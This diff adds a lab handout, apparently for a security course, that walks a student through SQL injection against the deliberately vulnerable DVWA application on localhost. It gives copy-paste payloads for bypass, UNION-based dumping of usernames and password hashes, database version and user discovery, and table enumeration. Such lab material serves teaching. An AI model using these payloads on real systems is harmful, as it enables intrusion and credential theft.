@@ -1,0 +1,54 @@
+EXPERIMENT 7 - MODULE 2: SQL INJECTION IN DVWA
+==============================================
+
+PREREQUISITE:
+1. XAMPP Apache + MySQL running.
+2. DVWA installed & Security set to "Low" (DVWA Security -> Low -> Submit).
+3. Add `login_user` table to `dvwa` database (needed for Query J):
+   - Open `http://localhost/phpmyadmin` -> click `dvwa` on left -> Import ->
+     select `sqlinjection\dvwa_add_login_user.sql` -> Go.
+
+EXECUTION STEPS:
+1. Login to DVWA (`http://localhost/DVWA-master/login.php`, admin / password).
+2. Click "SQL Injection" in left menu.
+3. Paste each command below in "User ID" box -> click Submit -> Take screenshot.
+
+QUERIES (A TO J) - EXACT COPY-PASTE:
+
+A. Basic lookup:
+   1
+   (Shows ID:1, First name: admin, Surname: admin)
+   2
+   (Shows ID:2, First name: Gordon, Surname: Brown)
+
+B. Find column count (ORDER BY):
+   1' order by 1#
+   1' order by 2#
+   1' order by 3#
+   (Column 1 & 2 work; 3 gives "Unknown column '3'" -> table has 2 columns.)
+
+C. Bypass / dump all rows:
+   1' or '1'='1
+   (Displays all users from DVWA users table.)
+
+D. Extract DVWA usernames & password hashes:
+   1' UNION select user, password from users#
+
+E. Current DB user & database name:
+   1' union select user(), database()#
+
+F. Database version:
+   1' union select null, version()#
+
+G. Current DB user (single column):
+   1' union select null, user()#
+
+H. Current database name (single column):
+   1' union select null, database()#
+
+I. List all table names:
+   1' union select null, table_name from information_schema.tables#
+   (Manual typo fix: `information_schema`, not `iformation_schema`.)
+
+J. Dump `login_user` table data:
+   1' union select null, concat(id, 0x0a, name, 0x0a, user_name, 0x0a, password) from login_user#
